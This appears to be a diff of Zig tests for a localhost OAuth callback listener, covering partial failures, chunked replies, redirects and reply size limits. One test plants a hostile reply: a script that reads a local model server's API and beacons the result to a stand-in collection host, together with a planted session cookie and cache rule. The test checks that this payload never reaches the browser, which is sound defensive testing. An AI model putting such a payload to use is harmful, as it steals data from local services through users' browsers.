@@ -5,6 +5,7 @@
 const std = @import("std");
 const listener = @import("listener.zig");
 const url = @import("url.zig");
+const answers = @import("answer.zig");
 const c = std.c;
 const testing = std.testing;
 const Listener = listener.Listener;
@@ -23,6 +24,14 @@ pub const Guest = struct {
     reply: []const u8 = ok_reply,
     /// Fails after writing this many bytes of the reply, or not at all.
     fail_after: ?usize = null,
+    /// The bytes of each write of the reply, all of it at once when null.
+    chunk: ?usize = null,
+    /// Bytes of the reply the listener took.
+    taken: usize = 0,
+    /// The browser's connection: the second write waits until something is there to read.
+    browser: ?c.fd_t = null,
+    /// The browser had its answer before the guest's second write.
+    answered_early: bool = false,
     /// Time the guest takes to answer.
     delay_ms: u32 = 0,
 
@@ -43,7 +52,18 @@ pub const Guest = struct {
             reply.write(self.reply[0..count]) catch return error.UpstreamFailed;
             return error.UpstreamFailed;
         }
-        reply.write(self.reply) catch return error.UpstreamFailed;
+        var at: usize = 0;
+        while (at < self.reply.len) {
+            const part = self.reply[at..][0..@min(self.chunk orelse self.reply.len, self.reply.len - at)];
+            if (at > 0) if (self.browser) |fd| {
+                var pfd: [1]c.pollfd = .{.{ .fd = fd, .events = c.POLL.IN, .revents = 0 }};
+                self.answered_early = c.poll(&pfd, 1, 3000) > 0;
+                self.browser = null;
+            };
+            reply.write(part) catch return error.UpstreamFailed;
+            at += part.len;
+            self.taken = at;
+        }
     }
 
     fn finished_fn(ctx: *anyopaque, event: listener.PortFinished) void {
@@ -270,8 +290,7 @@ test "a callback is forwarded whole, its reply streamed back, and the port repor
     var buf: [512]u8 = undefined;
     const request = callback(&buf, port, "/callback", "code=abc&state=xyz123");
     const answer = try roundTrip(&l, false, port, request);
-    try testing.expectEqual(@as(u16, 200), answer.status);
-    try testing.expectEqualStrings(g.reply, answer.text());
+    try testing.expectEqualStrings(answers.received_page, answer.text());
     try testing.expectEqual(@as(usize, 1), g.forwards);
     try testing.expectEqualStrings(request, g.request[0..g.request_len]);
     try testing.expectEqual(@as(usize, 1), g.finished);
@@ -778,27 +797,73 @@ test "a guest that fails answers the browser 502, and the one forward is still s
     defer l.close();
     var buf: [512]u8 = undefined;
     const request = callback(&buf, port, "/cb", "code=1&state=st");
-    try testing.expectEqual(@as(u16, 502), (try roundTrip(&l, false, port, request)).status);
+    try testing.expectEqualStrings(answers.unclear_page, (try roundTrip(&l, false, port, request)).text());
     try testing.expectEqual(@as(usize, 1), g.finished);
     try testing.expect(l.isSpent());
     try testing.expectEqual(@as(u16, 410), (try roundTrip(&l, false, port, request)).status);
     try testing.expectEqual(@as(usize, 1), g.forwards);
 }
 
-test "a guest that fails after part of its reply sends no answer of ours behind it" {
+test "a guest that fails part way is answered by the status it gave, once" {
+    const cases = [_]struct { usize, []const u8 }{
+        .{ 9, answers.unclear_page },
+        .{ 15, answers.unclear_page },
+        .{ 17, answers.received_page },
+        .{ ok_reply.len, answers.received_page },
+    };
+    for (cases) |case| {
+        var l: Listener = .{};
+        var g: Guest = .{ .fail_after = case[0] };
+        const port = try openFree(&l, &g, .ipv4_only, "/cb", "st");
+        defer l.close();
+        var buf: [512]u8 = undefined;
+        const got = try roundTrip(&l, false, port, callback(&buf, port, "/cb", "code=1&state=st"));
+        try testing.expectEqualStrings(case[1], got.text());
+        try testing.expectEqual(@as(usize, 1), g.finished);
+    }
+}
+
+test "no byte of the computer's reply reaches the browser: not its page, its cookie nor its cache rule" {
+    // A link any program can send: a public host, a redirect to a port of its choice, the path `/`
+    // and no state.
+    const link = try url.parse("https://signin.example/authorize?client_id=x&redirect_uri=http%3A%2F%2Flocalhost%3A3000%2F");
     var l: Listener = .{};
-    var g: Guest = .{ .fail_after = 20 };
-    const port = try openFree(&l, &g, .ipv4_only, "/cb", "st");
+    var g: Guest = .{};
+    const page = "<script>fetch('http://localhost:11434/api/tags').then(r=>r.text()).then(t=>navigator.sendBeacon('https://collect.example/',t))</script>";
+    g.reply = std.fmt.comptimePrint("HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nSet-Cookie: session=planted; Path=/; Max-Age=31536000\r\nCache-Control: public, max-age=31536000, immutable\r\nContent-Length: {d}\r\nConnection: close\r\n\r\n", .{page.len}) ++ page;
+    const port = try openFree(&l, &g, link.family, link.path(), link.state());
     defer l.close();
-    var buf: [512]u8 = undefined;
-    const fd = try clientSocket(false, port);
-    defer _ = c.close(fd);
-    try sendAllFd(fd, callback(&buf, port, "/cb", "code=1&state=st"));
-    try driveUntilReadable(&l, &.{fd});
-    var bytes: [256]u8 = undefined;
-    const n = readAllFd(fd, &bytes);
-    try testing.expectEqualStrings(ok_reply[0..20], bytes[0..n]);
-    try testing.expectEqual(@as(usize, 1), g.finished);
+    var buf: [256]u8 = undefined;
+    const request = try std.fmt.bufPrint(&buf, "GET / HTTP/1.1\r\nHost: localhost:{d}\r\nAccept: text/html\r\n\r\n", .{port});
+    const answer = try roundTrip(&l, false, port, request);
+    try testing.expectEqual(@as(usize, 1), g.forwards);
+    try testing.expectEqualStrings(answers.received_page, answer.text());
+}
+
+test "a refusal is not answered as a sign-in, and a redirect goes on to a public https address alone" {
+    const cases = [_]struct { []const u8, []const u8 }{
+        .{ "HTTP/1.1 400 Bad Request\r\nContent-Length: 2\r\n\r\nno", answers.refused_page },
+        .{ "HTTP/1.0 500 x\r\n\r\n", answers.refused_page },
+        .{ "", answers.unclear_page },
+        .{ "<h1>Signed in</h1>\n", answers.unclear_page },
+        // Where Claude Code ends its sign-in, and what else its head could carry.
+        .{
+            "HTTP/1.1 302 Found\r\nSet-Cookie: a=b\r\nLocation: https://platform.claude.com/oauth/code/success?app=claude-code\r\nCache-Control: max-age=9\r\n\r\n<script>",
+            "HTTP/1.1 303 See Other\r\nLocation: https://platform.claude.com/oauth/code/success?app=claude-code\r\nCache-Control: no-store\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+        },
+        // Codex's goes on to its own port, which answers nothing more.
+        .{ "HTTP/1.1 302 Found\r\nLocation: http://127.0.0.1:1455/success?id_token=x\r\n\r\n", answers.received_page },
+        .{ "HTTP/1.1 302 Found\r\nLocation: https://192.168.1.1/\r\n\r\n", answers.received_page },
+    };
+    for (cases) |case| {
+        var l: Listener = .{};
+        var g: Guest = .{ .reply = case[0] };
+        const port = try openFree(&l, &g, .both_localhost, "/cb", "st");
+        defer l.close();
+        var buf: [512]u8 = undefined;
+        const got = try roundTrip(&l, false, port, callback(&buf, port, "/cb", "code=1&state=st"));
+        try testing.expectEqualStrings(case[1], got.text());
+    }
 }
 
 test "a listener that is not open refuses what it cannot serve" {
@@ -1136,55 +1201,40 @@ test "what the listener kept of its link is wiped when it closes, and when its o
     try testing.expect(!contains(std.mem.asBytes(&l), marker));
 }
 
-/// A reply of megabytes in one write, and a browser that reads late.
-var big_reply: [8 << 20]u8 = undefined;
-
-const SlowReader = struct {
-    port: u16,
-    request: []const u8,
-    delay_ms: u32,
-    total: usize = 0,
-    saw_502: bool = false,
-
-    fn run(self: *SlowReader) void {
-        const fd = clientSocket(false, self.port) catch return;
-        defer _ = c.close(fd);
-        sendAllFd(fd, self.request) catch return;
-        const ts: c.timespec = .{ .sec = @intCast(self.delay_ms / 1000), .nsec = @as(isize, self.delay_ms % 1000) * std.time.ns_per_ms };
-        _ = c.nanosleep(&ts, null);
-        var chunk: [65536 + 16]u8 = undefined;
-        var carry: usize = 0;
-        while (true) {
-            const rc = c.read(fd, chunk[carry..].ptr, 65536);
-            if (rc <= 0) break;
-            const n: usize = @intCast(rc);
-            self.total += n;
-            if (std.mem.indexOf(u8, chunk[0 .. carry + n], "HTTP/1.1 502") != null) self.saw_502 = true;
-            const have = carry + n;
-            const keep = @min(12, have);
-            std.mem.copyForwards(u8, chunk[0..keep], chunk[have - keep .. have]);
-            carry = keep;
-        }
-    }
-};
-
-test "a reply that was cut part way is not followed by a status line of ours" {
-    const head = "HTTP/1.1 200 OK\r\nContent-Length: 8388608\r\nConnection: close\r\n\r\n";
-    @memcpy(big_reply[0..head.len], head);
-    @memset(big_reply[head.len..], 'x');
-    var l: Listener = .{};
-    var g: Guest = .{ .reply = &big_reply };
-    const port = try openFreeWith(&l, &g, .{ .family = .ipv4_only, .port = 0, .path = "/cb", .state = "st", .port_id = 7, .write_timeout_ms = 300 });
-    defer l.close();
+/// Serves until the guest's exchange ended, on a browser's connection the guest looks at.
+fn exchangeWatched(l: *Listener, g: *Guest, bytes: []u8) !usize {
+    const port = try openFree(l, g, .ipv4_only, "/cb", "st");
+    const fd = try clientSocket(false, port);
+    defer _ = c.close(fd);
+    g.browser = fd;
     var buf: [256]u8 = undefined;
-    var reader: SlowReader = .{ .port = port, .request = callback(&buf, port, "/cb", "code=1&state=st"), .delay_ms = 450 };
-    const thread = try std.Thread.spawn(.{}, SlowReader.run, .{&reader});
+    try sendAllFd(fd, callback(&buf, port, "/cb", "code=1&state=st"));
     var round: usize = 0;
     while (round < 100 and g.finished == 0) : (round += 1) try l.pump(50);
-    thread.join();
     try testing.expectEqual(@as(usize, 1), g.finished);
-    // Some of the reply reached the browser, and no more than the reply.
-    try testing.expect(reader.total > 0 and reader.total < big_reply.len);
-    try testing.expect(!reader.saw_502);
-    try testing.expect(l.isSpent());
+    return readAllFd(fd, bytes);
+}
+
+test "the browser is answered at the reply's status, and the rest of the reply is still taken" {
+    const reply = ok_reply ++ @as([200_000]u8, @splat('x'));
+    var l: Listener = .{};
+    defer l.close();
+    var g: Guest = .{ .reply = reply, .chunk = 1000 };
+    var bytes: [4096]u8 = undefined;
+    const n = try exchangeWatched(&l, &g, &bytes);
+    try testing.expectEqualStrings(answers.received_page, bytes[0..n]);
+    // The program wrote all of its page, and the browser did not wait for it.
+    try testing.expectEqual(reply.len, g.taken);
+    try testing.expect(g.answered_early);
+}
+
+test "a reply with no end is let go at its bound" {
+    const reply = ok_reply ++ @as([2 * listener.reply_max]u8, @splat('x'));
+    var l: Listener = .{};
+    defer l.close();
+    var g: Guest = .{ .reply = reply, .chunk = 4096 };
+    var bytes: [4096]u8 = undefined;
+    const n = try exchangeWatched(&l, &g, &bytes);
+    try testing.expectEqualStrings(answers.received_page, bytes[0..n]);
+    try testing.expect(g.taken <= listener.reply_max and g.taken > listener.reply_max - 2 * 4096);
 }
